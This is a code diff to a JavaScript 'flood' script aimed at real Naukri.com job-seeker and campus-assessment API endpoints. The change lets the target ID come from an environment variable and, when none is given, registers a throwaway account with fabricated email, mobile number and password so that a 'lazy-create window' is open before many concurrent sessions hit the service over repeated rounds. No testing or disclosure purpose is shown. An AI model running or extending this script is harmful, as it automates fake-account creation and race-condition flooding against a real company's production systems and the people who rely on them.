@@ -6,7 +6,7 @@ const RESMAN = 'https://www.naukri.com/cloudgateway-mynaukri/resman-aggregator-s
 const ASSESS = 'https://www.naukri.com/cloudgateway-ncjobseeker/fn-assessment-services/v0';
 const H309 = { 'Content-Type': 'application/json', appid: '309', systemid: '104' };
 const HC = { 'Content-Type': 'application/json', appid: '309', systemid: 'naukri-campus' };
-const TARGET = '352700066';
+let TARGET = process.env.TARGET || null;
 const SESSIONS = parseInt(process.env.SESSIONS || '10', 10);
 const ROUNDS = parseInt(process.env.ROUNDS || '30', 10);
 const log = (...a) => console.log('[flood]', ...a);
@@ -33,6 +33,16 @@ for (let i = 0; i < SESSIONS; i++) {
 }
 const live = cookies.filter(Boolean);
 log(`sessions ${live.length}/${SESSIONS}`);
+
+// fresh target with no attempt for this cycle, so the lazy-create window is open
+if (!TARGET) {
+  const tag = `${Date.now().toString().slice(-7)}${rnd(10, 99)}`;
+  const r = await fetch(`${RESMAN}/account`, { method: 'POST', headers: H309, body: JSON.stringify({ name: 'Flood Target', email: `flood.target.${tag}@gmail.com`, password: 'Campus@2027', mobile: `8${tag}00`.slice(0, 10), userType: 'fresher', cityId: '17', isFresher: true }) });
+  const j = await r.json();
+  TARGET = j.userId;
+  log('fresh target', TARGET, 'create', r.status);
+}
+if (!TARGET) process.exit(1);
 
 const seen = new Set();
 const perRound = [];
